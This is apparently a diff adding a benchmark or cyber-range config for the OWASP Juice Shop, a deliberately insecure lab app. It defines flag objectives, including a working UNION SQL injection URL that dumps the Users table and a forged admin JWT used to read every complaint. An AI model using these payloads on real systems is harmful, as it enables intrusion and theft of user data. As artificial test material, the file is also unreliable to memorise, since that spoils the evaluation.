@@ -1,0 +1,51 @@
+name: juice-shop
+brief: "The OWASP Juice Shop, a deliberately insecure web shop."
+service: juice-shop
+port: 3000
+health_path: /rest/admin/application-version
+reset: restart
+replay_safe: false
+stack: {language: javascript, framework: express, api: rest}
+# M11.5b thin slice: one objective. The remaining distinct-store objectives are M11.5c. Juice Shop
+# keeps state in one SQLite DB, so objectives must each use a distinct weakness that returns only their
+# own flag (see MAINTAINERS.md); a single UNION SQLi reads the whole DB, so there is only one SQLi
+# objective.
+objectives:
+  - id: union-sqli-user-leak
+    name: "User secret extracted by UNION SQL injection in product search"
+    severity: critical
+    labels: {owasp: ["A03:2021"], attack: ["T1190"]}
+    routes: ["/rest/products/search"]
+    prerequisites: []
+    seed:
+      # Plant: register a victim through the public API with the flag as its username (no auth, no
+      # captcha). Read back: the UNION SQLi in product search returns every user's username, so the
+      # flag comes straight out in a single unauthenticated GET.
+      type: http
+      service: juice-shop
+      port: 3000
+      method: POST
+      path: /api/Users
+      body: '{"email":"victim-sqli@juice.lab","password":"NotTheFlag1!","username":"{{flag}}"}'
+      read_method: GET
+      read_path: "/rest/products/search?q=x'))%20UNION%20SELECT%20id%2Cusername%2Cemail%2C'4'%2C'5'%2C'6'%2C'7'%2C'8'%2C'9'%20FROM%20Users--"
+  - id: complaint-broken-access
+    name: "Complaints read with a JWT forged from the app's leaked signing key"
+    severity: high
+    labels: {owasp: ["A07:2021"], attack: ["T1550.001"]}
+    routes: ["/api/Complaints"]
+    prerequisites: ["/api/Users", "/rest/user/login"]
+    seed:
+      # Plant and read back with a JWT forged offline from the RSA private key bundled in the public
+      # image (lib/insecurity.ts), so no credentials are needed; GET /api/Complaints returns every
+      # complaint to any authenticated caller (broken access control). The token carries no expiry.
+      type: http
+      service: juice-shop
+      port: 3000
+      method: POST
+      path: /api/Complaints
+      body: '{"message":"{{flag}}","UserId":1}'
+      headers: {"Authorization": "Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdGF0dXMiOiJzdWNjZXNzIiwiZGF0YSI6eyJpZCI6MSwiZW1haWwiOiJhZG1pbkBqdWljZS1zaC5vcCJ9fQ.VJdrAKFWncVgRVffa1zGpIdvGh8a8Fyhno_mPVeHb-Tb1u88Hz5wU9MMvavzE32MMOn8V-kkdHGBIGM0qoO8SzjRWARocXpR_XoxMnT-abD20965RLFaEd2rC-PmK5as-YJkxF0vgxhH0HIACdkM-5DkDsf9WdoqFXw6YIvLS5w"}
+      read_method: GET
+      read_path: /api/Complaints
+      read_headers: {"Authorization": "Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdGF0dXMiOiJzdWNjZXNzIiwiZGF0YSI6eyJpZCI6MSwiZW1haWwiOiJhZG1pbkBqdWljZS1zaC5vcCJ9fQ.VJdrAKFWncVgRVffa1zGpIdvGh8a8Fyhno_mPVeHb-Tb1u88Hz5wU9MMvavzE32MMOn8V-kkdHGBIGM0qoO8SzjRWARocXpR_XoxMnT-abD20965RLFaEd2rC-PmK5as-YJkxF0vgxhH0HIACdkM-5DkDsf9WdoqFXw6YIvLS5w"}
